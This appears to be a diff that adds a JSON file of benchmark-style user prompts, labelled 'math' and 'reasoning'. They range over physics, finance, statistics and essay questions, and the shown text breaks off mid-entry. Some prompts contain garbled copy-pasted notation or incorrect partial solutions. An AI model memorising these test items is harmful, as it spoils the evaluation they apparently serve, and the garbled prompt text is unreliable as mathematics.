@@ -1,0 +1,1502 @@
+[
+ {
+  "pid": "01d97b9c303b46ab",
+  "category": "math",
+  "prompt": "Consider a human population that is divided into three age classes; those\naged 0–15 years, those aged 15–30 years, and those aged 30–45 years. The\nLeslie matrix for the female population is given by\nL =[0 1 0.5; 0.9 0 0;0 0.8 0]\nGiven that the initial population distribution of females is x1^(0)= 10,000,\nx2^(0)= 15,000 and x3^(0) = 8,000, compute the number of females in each of\nthese groupings after\n(a) 225 years;\n(b) 750 years;\n(c) 1500 years."
+ },
+ {
+  "pid": "04bcbda4321f4a9f",
+  "category": "math",
+  "prompt": "Pretend you're the best mathematics professor in the world who can reason his teaching through self-questioning and not just throwing knowledge out of nowhere. you're unprecedented in presenting knowledge as answers to problems as a natural and logical path and not just magical recipes! write a chapter about matrix multiplication in a book that prepare layman to reach advanced level in deep learning. split your answer into 4 parts, write the first part now, and we can continue in subsequent queries in this conversation."
+ },
+ {
+  "pid": "054df393b04a4540",
+  "category": "math",
+  "prompt": "Given two infinite series A and B, where the partial sums of B are always smaller than the partial sums of A, can we conclude that the infinite series A is greater than B?"
+ },
+ {
+  "pid": "091c2a2cd2d94c78",
+  "category": "math",
+  "prompt": "Combination Lock.\nConsider an MDP with n states s1, s2, . . . , sn, where there are 2 actions a1, a2 at each state. At each state si, i < n action a1 takes the agent to the si+1 and for state sn, action a1 is a self-loop which keeps the agent in sn. At any state, action a2 takes the agent back to s1, except for the last state, which again has a self-loop. See the figure for an overall picture of the setting. R(si,aj) (reward of action aj at state si) is 0, except for (sn,a1), which has a value of 1. The agent takes one action at each step.\nWith uniform random policy, the agent at each state chooses one of the available actions uniformly at random. Now considering this combination lock MDP, answer the questions below. You need to show your work to receive full credit for each of the sections\n\n\nCompute the expected number of steps for the uniform random policy to go from state s1 to state sn.\nThe formula for Q(si,aj), ∀i,j for the uniform random policy considering a discounted\nreward setting with a discount factor of γ.\n(c) Prove that:\n∀i < n : Q(si,a1) > Q(si,a2)."
+ },
+ {
+  "pid": "0ec124d74e394e20",
+  "category": "math",
+  "prompt": "A steel bar with a square cross-section, side length\na = 40mm, is subjected to an axial tensile force of\nF = 300kN. The properties of the steel are: ESteel = 200GPa\nand 𝜈 = 0.3; 𝜎Y = 320 MPa; 𝜏Y = 260 MPa. Determine the reduction in lateral dimension caused by the\nforce F. "
+ },
+ {
+  "pid": "179dc71c9e034953",
+  "category": "math",
+  "prompt": "A man of mass M 5 75.0 kg is standing in a canoe of mass 40.0 kg that is 5.00 m long, as in Figure 8.12b. The far \nend of the canoe is next to a dock. From a position 0.500 m from his end of the canoe, he walks to the same position at the other \nend of the canoe. (a) Find the center of mass of the canoe–man system, taking the end of the dock as the origin. (b) Neglecting \ndrag forces, how far is he from the dock? (Hint: the final location of the canoe’s center of mass will be 2.00 m farther from the \ndock than the man’s final position, which is unknown.)"
+ },
+ {
+  "pid": "1909504a9264466b",
+  "category": "math",
+  "prompt": "Question 1: EOQ, varying t [15 points]\n(a) In class we showed that the average inventory level under the EOQ model was Q/2 when we look over a time period that is a multiple of T. What is this average inventory level over the period of time from 0 to t for general t? Provide an exact expression for this.\n\n(b) Using your expression above, plot the average inventory (calculated exactly using your expression from part a) and the approximation Q/2 versus Q over the range of 1 to 30.  Use t=100 and λ=2.\n\nNote that lambda is a keyword in python and using it as a variable name will cause problems. Pick a different variable name, like demand_rate.\n\nYou should see that the approximation is quite accurate for large t, like 100, and is less accurate for small t."
+ },
+ {
+  "pid": "1a8c1e89ce0d40ca",
+  "category": "math",
+  "prompt": "A wire is composed of aluminum with length ℓ1=0.550m\n and mass per unit length μ1=1.58g/m\n joined to a steel section with length ℓ2=0.803m\n and mass per unit length μ2=9.08g/m\n. This composite wire is fixed at both ends and held at a uniform tension of 150 N\n Given that this standing wave has 10 nodes including the nodes at the ends, find the lowest frequency standing wave that can exist on this wire, assuming there is a node at the joint between aluminum and steel"
+ },
+ {
+  "pid": "1c673cb102964444",
+  "category": "math",
+  "prompt": "Find a solution to a second-order differential equation with given initial conditions using the method of indefinite coefficients.\n\nDifferential equation:\ny''+2y'-y/x=3\n\nInitial condition:\ny'(0,2)=2\n\nInitial condition:\ny'(0.5)=1"
+ },
+ {
+  "pid": "1ef59e4291f146fb",
+  "category": "math",
+  "prompt": "explain it:\nProblem 4: solution\nservice rate µ1\narrivals, l 1\n2 service rate µ2\n0 1 2 i i+1\nl l l\nµ1 µ1+µ2 µ1+µ2\n…\n…\n• The ergodicity condition is l<µ1+µ2\n• Assuming µ1>µ2Michela Meo – TNG group - Politecnico di Torino Management and Content Delivery... - 17\nProblem 4: solution\n• Probability that the servers are busy (under ergodicity condition):\nU\n1\n= π\ni\ni=1\n∞∑\nand U\n2\n= π\ni\ni=2\n∞∑\n• Probability that a customer is served by second server:\nP\n2\n=\nX\n2\nX\n1\n+ X\n2\n=\nX\n2 λ\nX\n1\n= µ\n1\nπ\ni\ni =1\n∞∑\nand X\n2\n= µ\n2\nπ\ni\ni =2\n∞∑"
+ },
+ {
+  "pid": "2141af9fcb1642b9",
+  "category": "math",
+  "prompt": "Compute the length and the direction of the gradient of the function u = 1/r where r =sqrt(x^2+y^2+z^2) at a point M(x0, y0, z0). (Remark: the direction should be described by the unit vector having the same direction as ∇f)"
+ },
+ {
+  "pid": "2880f72c748f4a2b",
+  "category": "math",
+  "prompt": "Problem 3\nIn class, I showed that the 2nd column of the Romberg table was equivalent to Simpson’s 1/3\nRule. In a similar manner, show that the 3rd column of the table is equivalent to Boole’s Rule.\nDon’t derive the formula for the table – use the formula you were given. You may start with\nsymbolic representations of the 2nd column if you wish.\n\nThis is the formula we were given:\nI_Boole(h_3) = (16I_1/3(h_3) - I_1/3(h_2))/15, where h_3 = 1/2(h_2)"
+ },
+ {
+  "pid": "2bcc2599a83c4f02",
+  "category": "math",
+  "prompt": "Investor considers entering a 4-year forward contract for a delivery of USD 1 000 for which spot FX\nrate is 4.000 PLN/USD.\na. What should be the theoretical price for this contract, if 4Y spot market rates pa. under\ncontinuous compounding for USD and PLN markets are the following: 4% and 3% respectively?"
+ },
+ {
+  "pid": "2e421eb8e8ff4b5a",
+  "category": "math",
+  "prompt": "you're a professional math tutor. You're going to generate 10 multi-choice practice questions on the topic \" factors\" The questions will include conversion, addition, and subtraction of decimal fractions. Include solutions and the correct answer.  Make sure your calculation is correct. Don't make any mistake "
+ },
+ {
+  "pid": "33369d453616455d",
+  "category": "math",
+  "prompt": "A fixed point x* of\na map xt+1 = f (xt) is stable if it attracts all\nstarting points x0 as long as    they are close enough to x*. In other words, it means that iterations x0 → x1 . . . → xT should\nconverge to x*.\n\nLet δt\n= xt − x*  is the running distance of the\nprocess from the fixed point.  Assuming\nthat δt is small in comparison to xt, we obtain the approximation to the law of δt from the law of xt:\n\n�\n�\n+\n1\n=\n∣\n�\n�\n+\n1\n−\n�\n⋆\n∣\n=\n∣\n�\n(\n�\n�\n)\n−\n�\n⋆\n∣\n=\n∣\n�\n(\n�\n⋆\n+\n�\n�\n)\n−\n�\n⋆\n∣\n≃\n∣\n�\n�\n(\n�\n⋆\n)\n�\n�\n⋆\n∣\n \n�\n�\nδ \nt+1\n​\n =∣x \nt+1\n​\n −x \n⋆\n​\n ∣=∣f(x \nt\n​\n )−x \n⋆\n​\n ∣=∣f(x \n⋆\n​\n +δ \nt\n​\n )−x \n⋆\n​\n ∣≃ \n∣\n∣\n∣\n∣\n​\n  \ndx \n⋆\n​\n \ndf(x \n⋆\n​\n )\n​\n  \n∣\n∣\n∣\n∣\n​\n δ \nt\n​\n \n\nTherefore, fixed\npoint is stable if the factor in front of δt is\nless than one. If the absolute value of the derivative is larger than one, the\nfixed point is unstable.\n\nApply this formula for the specific case when function\nf (x) is given by the logistic map. Assume that 3 < a ≤ 4. Which one of the following\nstatements is correct for this range of a? Select all\ncorrect answers:"
+ },
+ {
+  "pid": "34e6d517d9e4421d",
+  "category": "math",
+  "prompt": "Let X be a uniform random variable with probability density function\npX(x) = (0.5 for 0 ≤ x ≤ 2 , 0 elsewhere)\nIf for each outcome of X we compute a new outcome corresponding to a variable Y using : y(x) = (-log x)/λ, for a λ > 0\nwhat is the probability density of Y in terms of λ? Note that log x is the natural logarithm of x\n"
+ },
+ {
+  "pid": "35a54553a5c44c2b",
+  "category": "math",
+  "prompt": "A certain country experienced a 5% increase in production this year, a 2% increase in its capital stock and a 3% increase in hours worked. Assuming a Cobb-Douglas production function, where labor corresponds for 30% of GDP, how much of the output growth is explained by the capital contribution?"
+ },
+ {
+  "pid": "3b32e61d07e84015",
+  "category": "math",
+  "prompt": "A model have 68accu in stock  price for next day . If reward be 3% and penalty 2% do some calculate for me for one dollar in five year tradind i vant to see every year my incame change"
+ },
+ {
+  "pid": "3baa6df7efb643ee",
+  "category": "math",
+  "prompt": "The stock of the Delta Corporation has a beta of 1.9. The stock recentlypaid an annual dividend of $1.60, and dividends are expected to grow at a rate of 10% indefinitely. The equity premium has averaged 8% in recent years, and it is expected to remain at this level for the foreseeable future. The relevant risk-free rate is5%. What is the maximum price you should pay for a share of the Delta Corporation, according to CAPM?"
+ },
+ {
+  "pid": "43f1a26a99f54ebc",
+  "category": "math",
+  "prompt": "n this question, you will work with the dataset “data.final.2023.Q4.csv” which gives the\nyt = the number of food deliveries received at a student dorm on each day of a one month\nperiod (t = 1, ... , 30). You fit a two-component Poisson mixture model to this data, where\nthe two Poisson components have different means lo < l1 . The parameter l0 represents the\nrate of food deliveries on non-busy days whereas l1 represents the rate of food deliveries on\nbusy days.\nAs part of your model, you should consider unobserved latent indicators Xt = 1 if day t is in\nthe busy component vs. X t = 0 if day t is in the non-busy hour component. The proportion\nof days a = P(X t = 1) in the busy component is also an unknown parameter. Assume a flat\nprior for each unknown parameter: p(a, lo , l1 ) μ 1\n(a) Use Bayes rule to derive (and simplify as much as possible) the joint posterior\ndistribution p(a, l o , l1, X | y ) of the unknown parameters and latent indicators for this\ntwo-component Poisson mixture model.\n"
+ },
+ {
+  "pid": "4710559e8f984881",
+  "category": "math",
+  "prompt": "Consider the same economy as in the previous question. Suppose at t=0, an investor with wealth\nw=100 wants to use it to buy equity instead of a bond. An equity contract is sE(x)=x. Since\nr=0%, a tradable equity has a price equal expected payoff, i.e. p=E[sE(x)].\na) For a=80, what fraction  of payoff does the investor obtain for p=100? \nb) For a=40, what fraction  of payoff does the investor obtain for p=100? \nSuppose equity is traded at price p=E[sE(x)].\nc) What is the information sensitivity of the equity for a=40 and a=80? \nd) Suppose a=40. Compare the information sensitivity of equity with the bond in 1(e). What\nis the intuition for the result? \ne) Suppose a<200 and a bond and equity have the same expected payoff. A bond always has\nsmaller information sensitivity than equity and other securities. Is this correct? "
+ },
+ {
+  "pid": "48f9600960c34a47",
+  "category": "math",
+  "prompt": "if b and c are vectors along the sides of the base if a tetrahedron, from one corner and a is the vector from that corner, along a slopong side, demonstrate that the volume of the tetrahedron is (1/6)|a.(b*c)"
+ },
+ {
+  "pid": "496b45d4e63c4eb8",
+  "category": "math",
+  "prompt": "Three resistors connected in parallel have an equivalent resistance of 2.5 k Ω. R has a resistance of 15 k Ω, R1 has a voltage drop of 25 V, and R3 dissipates electric energy at the rate of 25 mW. Determine R2 and R3\nΑ. 3.4 ΚΩ, 25 ΚΩ\nΒ. 1.67 ΚΩ, 30 ΚΩ\nC. 2.5 ΚΩ, 25 ΚΩ\nD. 1 ΚΩ, 30 ΚΩ"
+ },
+ {
+  "pid": "535225ef43a64eef",
+  "category": "math",
+  "prompt": "In a convex quadrilateral ABCD, diagonals AC and BD intersect at point E. It is known that AC bisects angle BAD, BC = CD, angle BCD = 160 degrees, angle CED = 130 degrees. Find angle ABD."
+ },
+ {
+  "pid": "57fce3e23b3c4fe6",
+  "category": "math",
+  "prompt": "suppose i have a square matrix with a standard deviation of one. now I fill its upper triangle with -infinity (but not the diagonal), and take the softmax of it, such that the sum of each row equals to one. what is the standard deviation of the new matrix?"
+ },
+ {
+  "pid": "6836f341b97d4a36",
+  "category": "math",
+  "prompt": "A motorcycle of length L (measured between the rear and front wheels) is driven off a\ncliff and falls by a vertical distance H . The motorcycle hits the ground at a distance D\naway from the cliff. Provide an approximate expression for the the number of rotations\nthe motorcycle would make before it hits the ground in terms of D, H , and L."
+ },
+ {
+  "pid": "6a71405c222f4ed3",
+  "category": "math",
+  "prompt": "In a phase III HPV vaccine efficacy study, please calculate the required number of HPV 16/18 type relevant CIN2+ events so that the study have 80% power to demostrate the study vaccine is superior to Placebo. Below are the assumptions for the calculation:\n\n1. two intervention groups, one is study vaccine, the other is Placebo\n2. randomization ratio between two groups is 1:1\n3. comparing with the Placebo, vaccine protective efficacy against HPV 16/18 type relevent CIN2+ is 80%\n4. the criteria of superority is the lower bound of 95% CI of the vaccine protective efficacy is >0%\n5. statistical significance level is one-sided 0.025\n6. study power is 80%\n\nPlease calculate how many HPV 16/18 type relevant CIN2+ events at least i need to observe in the study?"
+ },
+ {
+  "pid": "765aab9939d34977",
+  "category": "math",
+  "prompt": "A system consists of five components is connected in series as shown below.\n\n\n\nAs soon as one component fails, the entire system will fail. Assume that the components fail independently of one another.\n\n(a)\tSuppose that each of the first two components have lifetimes that are exponentially distributed with mean 93 weeks, and that each of the last three components have lifetimes that are exponentially distributed with mean 135 weeks. Find the probability that the system lasts at least 40 weeks.\n(b)\tNow suppose that each component has a lifetime that is exponentially distributed with the same mean. What must that mean be (in years) so that 83% of all such systems lasts at least one year?\n"
+ },
+ {
+  "pid": "7ab90d7f882a43e4",
+  "category": "math",
+  "prompt": "1.\tA project of 8 years. Investment in long term assets 500.000 $ at time zero (linear depreciation in 5 years), and of 200.000 $ at the end of the second year (linear depreciation in 4 years). Investment in working capital 4.000 $ during the first 5 years. EBIT is 55.000 $ for 2 years, then 5.000 $ for 4 years, and then 150.000 $ till the end of the project. Corporate tax rate is 30%. The first investment in long term assets is financed with equity, the second one with debt paying 5% interest rate. Compute the unlevered cash flow."
+ },
+ {
+  "pid": "7ffc857b9f894a12",
+  "category": "math",
+  "prompt": "explain in detail and derive the equation for inversion modelling of 1 dimensional vertical electrical sounding resistivity data using least squares method and root mean squares"
+ },
+ {
+  "pid": "8397ded1b2cc4161",
+  "category": "math",
+  "prompt": "https://i.imgur.com/iX1PgEh.png\nevaluate the following integral in this picture using 3 methods:\n(a) analytically;\n(b) single application of the trapezoidal rule;\n(c) multiple-application trapezoidal rule, with n=2 and 4;"
+ },
+ {
+  "pid": "89a8c732f87f45d2",
+  "category": "math",
+  "prompt": "A firm produces two goods for which the demand functions are given by the equations: \n\n𝑥 = 50 − 3𝑃𝑥\n\n𝑦 = 70 − 3𝑃𝑌\n\nWhere 𝑥 is the amount of output for one good, 𝑃𝑥 is the price of good 𝑥, 𝑃𝑦 is the price of good 𝑦 and 𝑄𝑦 is the amount of output for good y. The joint total cost function is given by: 𝐶 = 𝑥^2 + 6𝑥𝑦 + 𝑦^2 + 16\n\na) Find the values of 𝑥 ∗ and 𝑦 ∗ that maximise profit for the firm. Solve to the nearest 2 decimal places.\n\nb) What is the maximum level of profit? Prove that this is the maximum level of profit, rather than say the minimum profit.\n\n"
+ },
+ {
+  "pid": "8b9f1bd20e314d78",
+  "category": "math",
+  "prompt": "A = {1,8,7,3,2,6} B= {0,1,2, or 6,7,8,9} C = {8,1,7,5} D = {0,1,2,3,4,5,6} , U = {0,1,2,3,4,5,6,7,8,9} find M, (D\\C) \\cap M = (\\varnothing), M (\\subsetq) B, |M| = 3, 7 \\in M, M \\cap A \\cap B = \\varnothing"
+ },
+ {
+  "pid": "984eefa3549f4e41",
+  "category": "math",
+  "prompt": "Given two points A and B on the circumference of a circle C of radius r centered at the origin, give a smooth continuous function f which passes through points A and B and is orthogonal to C at points A and B. Assume this is in the xy-plane."
+ },
+ {
+  "pid": "a067ba5184b04f16",
+  "category": "math",
+  "prompt": "Electrical resistance is measured in ohms (Ω). The total resistance in a circuit that has three individual resistances x, y, and z is given by the formula R(x, y, z) = ( xyz / (yz + zx + xy )). Suppose at a given time x = 100 Ω, y = 200 Ω, and z = 300 Ω. Also, suppose x is increasing at a rate of 2 Ω/min, y is increasing at the rate of 1 Ω/min, and z does not change. Find the time rate of change of the total electrical resistance at this time."
+ },
+ {
+  "pid": "a35c3fe1cbe241ed",
+  "category": "math",
+  "prompt": "5. From the Value Line report, KS corp.’s beta is 0.80. The risk-free rate on Treasury bonds at the end of2021 was about 3%. Suppose that the expected market return was forecast at 10%, roughly in line withits historical average. The KS corp.’s earnings in 2021, 2022 and 2023 were $18, $21, and $24 per sharerespectively, and pays out 30% of its earnings in dividends at each year. The dividends were just paidand are expected to be paid annually. Value Line forecasts a steady-state growth from a dividend payout40% and an ROE of 12% after 2023.\n(a) What is the forecast price at which we can sell the shares at the end of 2023, when dividends areassumed to enter their constant-growth phase?"
+ },
+ {
+  "pid": "aa9ed250235d4abb",
+  "category": "math",
+  "prompt": "An unfair coin is tossed seven times and the event (head or tail) is recorded at each iteration. The observed sequence of events is D = (x1;x2;:::;x7) = ( head, head, tail, tail, head, head, head ). We assume that all tosses x1;x2;::: have been generated independently following the Bernoulli probability distribution.\n\nCompute the posterior distribution p(theta | D) where theta is the probability of success , and evaluate the probability that the next two tosses are head, that is, ∫ P(x8=head;x9=head | theta)p(theta | D) dtheta Also given the prior distribution p(theta) which is equal to 1 when 0<=theta<=1 else equal to 0 is given"
+ },
+ {
+  "pid": "ae5539cd880d4d58",
+  "category": "math",
+  "prompt": "Solve the following defective rate problem using the concepts learned about the geometric distribution. \n\nA machine that produces a special type of transistor (a component of computers) has a 2% defective rate. The production is considered a random process where each transistor is independent of the others.\n\n(1) What is the probability that the 10th transistor produced is the first with a defect?\n\n(2) What is the probability that the machine produces no defective transistors in a batch of 100?\n\n(3) On average, how many transistors would you expect to be produced until the first with a defect? What is the standard deviation?\n\n(4) Another machine that also produces transistors has a 5% defective rate where each transistor is produced independent of the others. On average how many transistors would you expect to be produced with this machine before the first with a defect? What is the standard deviation?\n\n(5) Based on your answers to parts (c) and (d), how does increasing the probability of an event affect the mean and standard deviation of the wait time until success?"
+ },
+ {
+  "pid": "af0476b3fcd6452f",
+  "category": "math",
+  "prompt": "(a) To find the absolute maximum of f(x) on the interval -1 ≤ x ≤ 7, we need to find the vertex of the parabola y = ax^2 + bx + c. In this case, a = -7, b = 4, and c = 0. The x-coordinate of the vertex can be found using the formula x = -b / 2a. Plugging in these values, we get:\n\nx = -4 / (-14)\nx = 4/7\n\nThe y-coordinate of the vertex can be found by plugging x = 4/7 into the equation y = -7x^2 + 4x + c. We already know that c = 0, so:\n\ny = -7(4/7)^2 + (4/7)(4/7) + 0\ny = -56/49\n\nTherefore, the absolute maximum of f(x) on the interval -1 ≤ x ≤ 7 is f(4/7) = (-56/49)/((-1)/(-1)) + (-280/(-38))/(8/(280/(-38))) which is approximately equal to -56.\n\n(b) To find the absolute minimum of f(x) on the interval -1 ≤ x ≤ 7, we need to find the vertex of the parabola y = ax^2 + bx + c. In this case, a = -7, b = -4, and c = -189. The x-coordinate of the vertex can be found using the formula x = -b / (2a). Plugging in these values, we get:\n\nx= (-b)/((-2)a) (a=-7 , b=-4 ,c=-189 ) x= (-(-4))/(2(-7)) x= (b)/(-a)=(-c)/(-a)=-b/(2a)=(-c)/(ax+b)=-c/(ax+b)=-c/(ax+b)=-c/(ax+b)=-c/(ax+b)=(-3)/(-56) or approximately equal to 0 . Therefore CORRECT AND COMPLETE THIS"
+ },
+ {
+  "pid": "b5e0356892f24d42",
+  "category": "math",
+  "prompt": "Consider a 32-bit logical address space with the following paging scheme, and each table entry occupies 4 bytes:\npage number = 20 bit\npage offset = 12 bit\n1) how much storage space in MB would be needed for the page table?\n\nConsider a 32-bit logical address space with the following paging scheme, and each table entry occupies 4 bytes:\nfirst level page number: 8 bit\nsecond level page number: 12 bit\npage offset: 12 bit\n2) how many entries are in the first level page table? how many entries are in the second level page table?\n3) how much  space is occupied in memory by the page tables for a process that has 2GB of space allocated (in KB)? Show your working steps.\n\n4) Assume the page table is stored in memory. If a memory reference takes 80 nanoseconds, how long will a paged memory reference take? If we add TLBs, and if 75% of all page-table references are found in the TLBs, what is the effective reference time? (Suppose TLB access time is 2 nanoseconds for a cache hit.)"
+ },
+ {
+  "pid": "b726d90223c44337",
+  "category": "math",
+  "prompt": "Use the telescoping or substitution technique on the following recurrence (assume 𝑛 is a power of 2):\nT(n) = 4T(n/2) + n2\n for n > 1 where T(n) = 3 if n = 1\na. Find a non-recursive equation for T(n).\nb. Prove by induction that the original T(n) is equivalent to the equation derived in (a)."
+ },
+ {
+  "pid": "ca96dbdbfbb54ba4",
+  "category": "math",
+  "prompt": "A 70.0-kg man and a 55.0-kg woman holding a 2.50-kg purse on ice skates stand facing each \nother. (a) If the woman pushes the man backwards so that his final speed is 1.50 m/s, with \nwhat average force did she push him, assuming they were in contact for 0.500 s? (b) What is \nthe woman’s recoil speed? (c) If she now throws her 2.50-kg purse at him at a 20.0° angle \nabove the horizontal and at 4.20 m/s relative to the ground, what is her subsequent speed?"
+ },
+ {
+  "pid": "ce190779403d4380",
+  "category": "math",
+  "prompt": "Guitars should have the tensions of all their strings roughly equal to one another, to avoid\nputting too much stress on the top compared to the bottom (for example). The tension\ncan be varied without changing the pitches by using different string gauges (diameters),\nthrough the equation v =\np\nFT /µ.\n(a) Find the relationship between velocity and frequency. You may need to dig through\nyour notes.\n(b) The low E has a frequency of 82.4 Hz and the high E vibrates at 329.6 Hz. Assuming you want to keep the tension on both strings constant, should the linear mass\ndensity of the high E string be greater or less than that of the low E string, and by a\nfactor of how much? Also assume that any entities other than v are constant.\n(c) Assume 0.046 inches as the gauge (diameter) of the low E string, and a linear density\nof 0.00002215 lb/in. On the other hand, the volumetric density (our familiar density) and\nlength of our steel strings must be constant. Using this information, what should be the\nlinear density and gauge of the high E string?\nFor comparison, a typical electric guitar uses 10 gauge, i.e. the high E string has a\ndiameter of 0.010 inches."
+ },
+ {
+  "pid": "d0668eb3f96047d4",
+  "category": "math",
+  "prompt": "Suppose for any natural number n, 5 to the nth power is equivalent to 1 modulo 8 if and only if n is even. Find all natural number n such that 4 to the nth power plus 24 to the nth power plus 501 to the nth power is a perfect square."
+ },
+ {
+  "pid": "dc4ae450bc4844ec",
+  "category": "math",
+  "prompt": "Let A = \\boldsymbol{A} = \\left(\\begin{array}{ccc} 1 & -2 & 0 \\\\ 1 & -1 & 0 \\\\ -2 & -1 & -2 \\end{array}\\right)\n\na. Compute the characteristic polynomial of A\nb. Prove that A is not diagonalizable"
+ },
+ {
+  "pid": "dfa80283e7474de6",
+  "category": "math",
+  "prompt": "A commercial radio broadcast station sends an FM signal between 88 MHz and 108 MHz. The max frequency deviation allowed for the FM transmission is ± 75 kHz. If a maximum audio signal of 20Vp,15 kHz with sensitivity 3000Hz/v is air broadcasted with one of the FM channel, then\n\n(i) Find the percentage of modulation of the transmission \n(ii) Maximum and minimum frequency if the center frequency is 90.3 MHz \n(iii) Modulation index \n(iv) Bandwidth using Bessel function and Carson’s Rule \n(v) Total transmitted power if the measured unmodulated carrier power through a 50Ω antenna is 16 Watts."
+ },
+ {
+  "pid": "e00ba8b58d8e4b15",
+  "category": "math",
+  "prompt": "The shoelace algorithm for these points \"Y:10,X:1\nY:10,X:7\nY:5,X:7\nY:5,X:5\nY:3,X:5\nY:3,X:7\nY:1,X:7\nY:1,X:2\nY:3,X:2\nY:3,X:1\nY:5,X:1\nY:5,X:3\nY:8,X:3\nY:8,X:1\nY:10,X:1\n\" gives me 42. But if I draw it out I get this\".#######\n.#.....#\n.###...#\n...#...#\n...#...#\n.###.###\n.#...#..\n.##..###\n..#....#\n..######\n........\n\" which shows that there are 62 items within the border of '#'"
+ },
+ {
+  "pid": "e682f58cfc314782",
+  "category": "math",
+  "prompt": "20.Suppose the current free cash flow for ABC Ltd. is $5m. This is expected to grow at a rate of 4% over the next 5 years. The current WACC for ABC Ltd. is 8%. If the current US 10-year yield is 5%, what is the present value of the terminal value after a\n5-year DCF? (starting from this year)\na. $175m\nb. $150m\nс. $125m\nd. $100m"
+ },
+ {
+  "pid": "e6e31227c3f54930",
+  "category": "math",
+  "prompt": "2. A thin-walled cylinder has a diameter of 300 mm and a wall thickness of 2 mm. The cylinder is subjected to an internal pressure of 5 MPa. The material of the cylinder has a Poisson's ratio (𝜈) of 0.3\nand a modulus of elasticity of 200 GPa. Determine:\na. The radial stress and tangential stress in the cylinder.\nb. The volumetric strain and the change in volume of the cylinder due to the internal pressure"
+ },
+ {
+  "pid": "e73757ffc6fb437f",
+  "category": "math",
+  "prompt": "Randomly select a number from the following five numbers -2, -1, -1/2, 1,2, and denote it as a. Suppose the system of inequalities with respect to X: {2x+7 geq 9 and X-a<0} has no solution, and the solution of a/(2x-3) +(a-2)/(2x-3) =-1 is a positive non integer fraction. Find the sum of all valid values of a\n"
+ },
+ {
+  "pid": "0191535f55e0446a",
+  "category": "reasoning",
+  "prompt": "You are responsible for the technical documentation of the IVDR medical software product description. Give a risk analysis for a software called FILE UPLOADER which is used by the PC user to upload image file sets to the receiving server for further processing."
+ },
+ {
+  "pid": "04c2d53309d640fc",
+  "category": "reasoning",
+  "prompt": "The famous cosmologist, the late Stephen Hawking, once said that humanity is the chemical garbage of planet Earth, without developing his thought in detail, What arguments \"for\" and \"against\" this statement could you give?"
+ },
+ {
+  "pid": "058f144d0a89451a",
+  "category": "reasoning",
+  "prompt": "Question 1\n2\n Points\n\n\nGalt Industries has 50 million shares outstanding and a market capitalization of $1.25 billion. It also has $750 million in debt outstanding. Galt Industries has decided to delever the firm by issuing new equity and completely repaying all the outstanding debt. Assume perfect capital markets. Suppose you are a shareholder in Galt industries holding 100 shares, and you disagree with this decision to delever the firm. You can undo the effect of this decision by:\n\n\nBorrowing $1500 and buying 60 shares of stock\n\n\nSelling 32 shares of stock and lending $800\n\n\nBorrowing $1000 and buying 40 shares of stock\n\n\nSelling 40 shares of stock and lending $1000"
+ },
+ {
+  "pid": "0693c7eb853b46e4",
+  "category": "reasoning",
+  "prompt": "7 . C onsider a grammar G is given as follows\nS → AB | aaB\nA → a | Aa\nB → b\nDetermine wh ether t he grammar G is ambiguous or not. If G is ambiguous,\nconstruct an unambi guous grammar equi valent to G."
+ },
+ {
+  "pid": "06de6f80e1af4252",
+  "category": "reasoning",
+  "prompt": "Consider a game in which balls are divided among three boxes. First, I choose a box from among the three boxes, and then I choose ball at random from that particular box. Box 1 contains 1 white and 3 black ball; Box 2 contains 2 white and 2 black ball; Box 3 contains 3 white and 1 black ball. After you see what color ball I pick, you guess which Box I chose from, and the game is played over and over. Your objective is to guess the box correctly as often as possible.\n\n(a) Suppose you know that I pick a box at random with probability (1/3, 1/3, 1/3). Your strategy is to guess the box with the highest posterior probability, given the observed color. What fraction of the time are you likely to be correct?\n\n(b) Suppose you use the guessing strategy from (a), but I was, in fact, randomizing with probabilities (1/4, 1/2, 1/4) instead. Now how would your strategy perform?\n\n(c) Suppose you knew I was randomizing with either set of prior probabilities. How would you guess which one, and what would you do?"
+ },
+ {
+  "pid": "147f84e68d904d39",
+  "category": "reasoning",
+  "prompt": "As you are the law school student GPT. And think and write down the answer. “Challenges in interpreting and applying corporate social responsibility effectively by Australian public company directors is due to their concerns of failing in their duties as directors.”. Social activists can try to enforce CSR but the courts support directors”. Do you agree with this statement? Discuss. In answering the question, name at least 1 significant case in its interpretation and the relevant section of the Corporations Act 2001(Cth) in your answer relating to directors’ duties and CSR. Also, use the Australasian Centre for Corporate Responsibility Inc. (ACCR) v Commonwealth Bank of Australia to prove the conclusion?"
+ },
+ {
+  "pid": "23e22f2185e04036",
+  "category": "reasoning",
+  "prompt": "Please discuss the global climate movement's success or failure in influencing long-term policies and creating a counter-hegemony regarding climate issues. Please be extremely complex and specific, write something that when professors read it, they will say \" wow we have never seen a perspective like this on this subject\""
+ },
+ {
+  "pid": "24693fb61d044ff7",
+  "category": "reasoning",
+  "prompt": "\nIs globalization/GVCs the one we should blame for insecure supply of medical goods\nduring the pandemic? Is reshoring or localization of production the best approach to\ndeal with a crisis like Covid-19 or similar crises?"
+ },
+ {
+  "pid": "2b61d1b3c3b14145",
+  "category": "reasoning",
+  "prompt": "https://www.climate.gov/news-features/understanding-climate/climate-change-global-sea-level#:~:text=Global%20mean%20sea%20level%20has,of%20seawater%20as%20it%20warms.  Find at least 3 good instances where the science behind the article, topic or news item\nwas good. Point out 2 places in each one that demonstrate good science techniques.\nMake it obvious.\no Find at least 2 instances where good science principles were not used. This should be\nfairly easy. Point out 2 fallacies or instances of pseudo or poor use of science"
+ },
+ {
+  "pid": "34d14259155c4c61",
+  "category": "reasoning",
+  "prompt": "Line by line, please interpret this poem: \"Embody me\nRancid human\nLost and foul\nTear meat\nWith no remorse\n\nDread-dusted decay\nThe grim quiet\nOf reckless reverie\nMorph this melting skeleton\nMy time-worn mutation\nOf unfolding bone\nAnd undulating spine\n\nAmber-trapped transition\nVile spectre\nOf quixotic mercy\nAnd cerulean toes\nSubtle clay shapes\nDrip a pool\nFrom the mould\nCandle-glow gleams\nA sun-forgotten dance\nOf pallid pulses\nAnd stifled sound\n\nThe monotonous dull tick\nOf a clock long dead\nMutation attained\nMalleable self\nHardened still\nGlossy seal\nLustrous bright\""
+ },
+ {
+  "pid": "363f1e97e4a14a26",
+  "category": "reasoning",
+  "prompt": "The Poisson experiment is characterized as follows:\n\nnumber of events occurring in a fixed interval of time or space;\nthose events happen with a known average rate; and\nthose events are independent of the time since the last event.\nBased on the above characteristics,\n\nThink of a Poisson experiment example from the contemporary art world.\n Describe how the selected experiment meets all the characteristics of a Poisson experiment.\nThe Poisson distribution may also be used to approximate the binomial distribution. Explain this relationship with an example."
+ },
+ {
+  "pid": "36a90c7f89da4877",
+  "category": "reasoning",
